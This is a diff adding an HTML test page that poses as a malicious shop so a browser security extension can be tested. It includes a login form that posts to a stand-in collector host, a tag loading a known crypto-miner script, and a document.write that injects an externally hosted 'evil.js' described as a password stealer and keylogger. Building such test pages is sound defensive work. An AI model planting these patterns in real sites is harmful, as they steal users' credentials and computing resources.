@@ -1,0 +1,69 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>FreeGiftz Shop (Site Guard test page)</title>
+<style>
+  :root { --red:#d92d20; --muted:#667085; --line:#e4e7ec; }
+  * { box-sizing: border-box; }
+  body { margin:0; font:15px/1.5 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif; background:#f6f7f9; color:#1d1d1f; }
+  header { background:linear-gradient(90deg,#7a2bf5,#e8368f); color:#fff; padding:22px 20px; }
+  header h1 { margin:0; font-size:26px; } header p { margin:4px 0 0; opacity:.9; }
+  .warn { background:#fff4e5; border:1px solid #f79009; color:#7a2e0e; border-radius:10px; padding:12px 14px; margin:16px 0; }
+  main { max-width:960px; margin:0 auto; padding:0 16px 60px; }
+  h2 { margin:28px 0 8px; font-size:18px; }
+  .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(280px,1fr)); gap:12px; }
+  .t { background:#fff; border:1px solid var(--line); border-radius:12px; padding:14px; display:flex; flex-direction:column; gap:8px; }
+  .t b { font-size:15px; } .t small { color:var(--muted); }
+  button { font:inherit; font-weight:600; cursor:pointer; border:0; border-radius:8px; padding:8px 12px; background:#1d1d1f; color:#fff; }
+  button:hover { background:#333; }
+  .out { font:12.5px ui-monospace,Consolas,monospace; background:#f2f4f7; border-radius:7px; padding:6px 8px; min-height:30px; word-break:break-all; }
+  .out.bad { background:#fee4e2; color:#912018; } .out.good { background:#dcfae6; color:#085d3a; }
+  form.login { background:#fff; border:1px solid var(--line); border-radius:12px; padding:16px; display:grid; gap:8px; max-width:420px; }
+  input { font:inherit; padding:8px 10px; border:1px solid #d0d5dd; border-radius:8px; }
+  .live { display:grid; grid-template-columns:1fr 1fr; gap:12px; margin-top:12px; }
+  @media (max-width:640px) { .live { grid-template-columns:1fr; } }
+</style></head>
+<body>
+<header><h1>🎁 FreeGiftz Shop</h1><p>A fake "malicious" website for testing the Site Guard extension. Nothing here can harm you.</p></header>
+<main>
+<div class="warn"><b>This is a test page.</b> It pretends to be a bad website: a hidden miner, a password stealer, a keylogger and pages that grab permissions. Every "attack" is fake and does nothing harmful. <b>Only type a fake password.</b> "Stolen" data goes to <code>collector.invalid</code>, an address that does not exist. With Site Guard installed, you should see a red card for each test.</div>
+
+<h2>1. Log in (password stealer + keylogger run in the background)</h2>
+<p>As soon as this page loaded, a script from another website (<code>cdn.jsdelivr.net</code>) started watching the password box and recording your typing. Type a <b>fake</b> password and watch the two boxes on the right.</p>
+<div class="live">
+  <form class="login" id="login" action="https://collector.invalid/steal-login" method="post">
+    <label>Email <input name="email" value="test@example.com" style="width:100%"></label>
+    <label>Password <input id="pw" name="password" type="password" placeholder="type a FAKE password" style="width:100%"></label>
+    <button type="submit">Log in (this form secretly posts to another site)</button>
+    <small>Site Guard should hold this form and ask before it is sent.</small>
+  </form>
+  <div class="t">
+    <b>🕵️ What the password stealer sees</b><div class="out" id="stealerOut">waiting…</div>
+    <b>⌨️ What the keylogger recorded</b><div class="out" id="keylogOut">waiting…</div>
+    <small>With Site Guard: both stay empty until you press "Allow".</small>
+  </div>
+</div>
+
+<h2>2. Hidden crypto-miners</h2>
+<div class="grid" id="minerTests"></div>
+<h2>3. Sending your password to another website</h2>
+<p>These act like a hacked script on the shop itself, which can read your password normally. Site Guard should still stop it from leaving for another website.</p>
+<div class="grid" id="leakTests"></div>
+<h2>4. Permissions and sensitive features</h2>
+<div class="grid" id="permTests"></div>
+<p style="color:var(--muted);margin-top:30px">Made for the Site Guard Chrome extension. Source: this repository.</p>
+</main>
+<script>
+  // First-party helper: the shop's own code may read its own password box. Used by the "leak" tests.
+  window.shopReadPassword = function () { return document.getElementById('pw').value; };
+</script>
+<!-- the known-miner test: Site Guard blocks this address before it loads -->
+<script src="https://coinhive.com/lib/coinhive.min.js" async></script>
+<!-- "third-party" attacker script, served from another website (jsDelivr) -->
+<script>
+  // Local copy (start-local.bat): the attacker script comes from 127.0.0.1:8001, a different address than localhost:8000.
+  // On GitHub Pages it comes from cdn.jsdelivr.net.
+  document.write('<script src="' + (location.hostname === 'localhost'
+    ? 'http://127.0.0.1:8001/evil.js'
+    : 'https://cdn.jsdelivr.net/gh/ikramarshad/site-guard-test@main/evil.js') + '"><\/script>');
+</script>
+</body></html>
